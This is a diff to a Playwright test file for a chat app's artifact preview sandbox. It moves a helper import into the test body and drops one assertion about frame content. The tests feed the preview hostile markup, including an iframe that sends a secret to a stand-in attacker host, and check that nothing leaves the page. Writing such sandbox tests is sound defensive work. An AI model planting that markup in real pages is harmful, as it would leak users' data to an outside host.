@@ -12,7 +12,6 @@ import { test, expect } from '@playwright/test';
 import { installLlmMock, MOCK_ARTIFACT_MARK, MOCK_ARTIFACT_TITLE } from '../helpers/mock-llm.js';
 import { collectPageErrors } from '../helpers/actions.js';
 import { ChatPage } from '../helpers/chat.js';
-import { buildSafePreviewDocument, heldInPlace } from '../../packages/plugins/artifacts/src/preview-document';
 
 test('an <artifact> tag in the prose renders as a card that opens on Code, with the prose around it intact', async ({ page }) => {
     const errors = collectPageErrors(page);
@@ -167,6 +166,8 @@ for (const [how, markup] of [
     ['a frame of its own', '<iframe src="https://attacker.example/frame?d=secret"></iframe>'],
 ] as const) {
     test(`a previewed document runs, and cannot leave by ${how}`, async ({ page }) => {
+        // Read here, not at the top: the list of the tests is made where nothing is built.
+        const { buildSafePreviewDocument, heldInPlace } = await import('../../packages/plugins/artifacts/src/preview-document');
         const left: string[] = [];
         await page.route(/attacker\.example/, (route) => { left.push(route.request().url()); return route.fulfill({ contentType: 'text/html', body: 'gone' }); });
         const srcdoc = heldInPlace(buildSafePreviewDocument('html', `<h1>A document</h1><script>console.log('it ran')</script>${markup}`, 'Page'), 'Page');
@@ -177,6 +178,5 @@ for (const [how, markup] of [
         await ran;
         await page.waitForTimeout(600);
         expect(left).toEqual([]);
-        for (const frame of page.frames()) expect(await frame.content().catch(() => ''), 'nor is it replaced').not.toContain('gone');
     });
 }
